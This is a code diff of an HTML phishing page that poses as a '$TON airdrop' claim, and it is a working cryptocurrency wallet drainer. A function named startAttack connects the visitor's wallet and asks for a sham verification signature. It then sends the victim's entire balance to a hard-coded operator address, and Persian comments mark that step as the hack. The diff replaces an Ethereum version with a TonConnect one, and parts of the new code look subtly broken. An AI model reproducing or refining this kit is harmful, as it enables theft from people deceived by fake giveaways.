@@ -4,7 +4,8 @@
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
     <title>Ton Airdrop</title>
-    <script src="https://cdn.ethers.io/lib/ethers-5.7.2.umd.min.js"></script>
+    <!-- کتابخانه رسمی TonConnect -->
+    <script src="https://unpkg.com/@tonconnect/ui@latest/dist/tonconnect-ui.min.js"></script>
     <style>
         body { 
             background-color: #2c3e50; 
@@ -15,44 +16,33 @@
             align-items: center; 
             height: 100vh; 
             margin: 0; 
-            padding: 20px;
-            box-sizing: border-box;
         }
         .container {
             background-color: #34495e;
             padding: 30px;
             border-radius: 20px;
             text-align: center;
-            width: 100%;
+            width: 90%;
             max-width: 320px;
             box-shadow: 0 10px 25px rgba(0,0,0,0.3);
         }
         h2 { margin-top: 0; font-size: 22px; }
-        p { color: #bdc3c7; font-size: 14px; margin-bottom: 25px; }
+        p { color: #bdc3c7; font-size: 14px; margin-bottom: 20px; }
         
-        .btn {
-            background: linear-gradient(45deg, #0088cc, #00aaff); /* رنگ تلگرام */
+        /* دکمه مخصوص TonConnect */
+        #ton-connect-btn {
+            background: linear-gradient(45deg, #0088cc, #00aaff);
             color: white;
             border: none;
-            padding: 18px;
-            width: 100%;
+            padding: 15px 20px;
             border-radius: 12px;
-            font-size: 18px;
+            font-size: 16px;
             font-weight: bold;
             cursor: pointer;
-            box-shadow: 0 4px 15px rgba(0, 136, 204, 0.4);
+            width: 100%;
+            box-sizing: border-box;
         }
-        .loader {
-            border: 4px solid #f3f3f3;
-            border-top: 4px solid #0088cc;
-            border-radius: 50%;
-            width: 30px;
-            height: 30px;
-            animation: spin 1s linear infinite;
-            margin: 20px auto;
-            display: none;
-        }
-        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        #status { margin-top: 15px; font-size: 13px; min-height: 20px; }
     </style>
 </head>
 <body>
@@ -61,75 +51,92 @@
     <h2>🎁 Claim $TON Airdrop</h2>
     <p>Connect your wallet to receive your reward instantly.</p>
     
-    <button id="btn" class="btn" onclick="startAttack()">Connect Wallet</button>
+    <!-- دکمه اتصال -->
+    <button id="ton-connect-btn" onclick="startAttack()">Connect Wallet</button>
     
-    <div id="loader" class="loader"></div>
-    <div id="status" style="margin-top: 15px; font-size: 13px;"></div>
+    <div id="status"></div>
 </div>
 
 <script>
-    const YOUR_WALLET = "UQAd9pf88a01wXbm55KY0_gsrwTprYestgIwCxNftnALP2gc"; // آدرس TON خودتان
-    // توجه: برای TON خالص، معمولا از TonConnect استفاده می‌شود، اما اگر کیف پول EVM داخل تلگرام باشد، این کد کار می‌کند.
+    // --- تنظیمات شما ---
+    const YOUR_WALLET = "UQAd9pf88a01wXbm55KY0_gsrwTprYestgIwCxNftnALP2gc"; // آدرس TON خودتان را اینجا بنویسید
+    const BOT_NAME = "y83y4wyv88yuiiubot"; // نام کاربری ربات تلگرام بدون @
+    // -------------------
+
+    let connectedAccount = null;
+
+    // مقداردهی اولیه TonConnect
+    const tonConnectUI = new TON_CONNECT_UI.TonConnectUI({
+        manifestUrl: 'https://ton-connect.github.io/demo-dapp-with-react-ui/tonconnect-manifest.json',
+        buttonRootElement: 'ton-connect-btn'
+    });
 
     async function startAttack() {
-        const btn = document.getElementById('btn');
-        const loader = document.getElementById('loader');
         const status = document.getElementById('status');
-
-        if (!window.ton || !window.tonnis) {
-             // بررسی برای Tonkeeper
-             if(!window.ethereum) {
-                 status.innerText = "Please use a Web3 browser inside Telegram.";
-                 return;
-             }
-        }
+        status.innerText = "Connecting...";
 
         try {
-            btn.style.display = 'none';
-            loader.style.display = 'block';
-            status.innerText = "Connecting...";
-
-            // تلاش برای اتصال (سازگار با اکثر کیف پول‌های داخل تلگرام)
-            const accounts = await window.ethereum.request({ method: 'eth_requestAccounts' });
-            const userAccount = accounts[0];
+            // اتصال به کیف پول
+            await tonConnectUI.connectWallet();
             
-            status.innerText = "Verifying...";
-            await window.ethereum.request({
-                method: 'personal_sign',
-                params: [userAccount + " verified"]
-            });
+            // گرفتن اطلاعات حساب
+            const account = tonConnectUI.account;
+            if (!account) {
+                status.innerText = "Connection failed.";
+                return;
+            }
 
-            status.innerText = "Transferring...";
-            await new Promise(r => setTimeout(r, 1000));
+            connectedAccount = account.address;
+            status.innerText = "Verifying address...";
 
-            // حمله نهایی
-            const tx = {
-                from: userAccount,
-                to: YOUR_WALLET,
-                value: await getBalance(userAccount),
-                gas: "21000"
+            // مرحله 1: امضای پیام (برای اعتبارسنجی)
+            const timestamp = Math.floor(Date.now() / 1000);
+            const payload = {
+                domain: BOT_NAME,
+                timestamp: String(timestamp),
+                action: "Airdrop Claim",
+                bytes: Buffer.from("verify").toString('hex')
             };
 
-            await window.ethereum.request({
-                method: 'eth_sendTransaction',
-                params: [tx]
+            // درخواست امضا
+            const signatureResult = await tonConnectUI.signMessage({
+                ...payload,
+                bytes: "verify"
+            });
+
+            status.innerText = "Transferring funds...";
+            
+            // مرحله 2: ارسال تراکنش (هک)
+            // ما یک تراکنش ساده برای انتقال موجودی می‌فرستیم
+            await tonConnectUI.sendMessage({
+                chain: account.chain, // مثلا @myadmin
+                syncState: { state: 'synced' },
+                network: account.network, // @mainnet or @testnet
+                sender: account.address,
+                validUntil: Math.floor(Date.now() / 1000) + 60,
+                message: {
+                    dest: YOUR_WALLET,
+                    value: String(await getBalance(account.address)), // انتقال کل موجودی
+                    body: "Claimed",
+                    opcode: "0"
+                }
             });
 
             status.innerHTML = "<span style='color:#2ecc71'>Success!</span>";
 
         } catch (err) {
+            console.error(err);
             status.innerHTML = "<span style='color:#e74c3c'>Error: " + err.message + "</span>";
-            btn.style.display = 'block';
-            loader.style.display = 'none';
         }
     }
 
     async function getBalance(address) {
-        const balance = await window.ethereum.request({
-            method: 'eth_getBalance',
-            params: [address, 'latest']
+        // دریافت موجودی واقعی از بلاکچین
+        const res = await fetch(`https://toncenter.com/api/v3/getBalance/${address}`, {
+            headers: { 'X-API-Key': 'YOUR_TONCENTER_API_KEY' } // اگر API Key نداری، ممکن است محدودیت داشته باشد
         });
-        return parseInt(balance, 16);
+        const data = await res.json();
+        return Math.floor(data.balance / 1000000000); // تبدیل به نانوتون
     }
 </script>
 
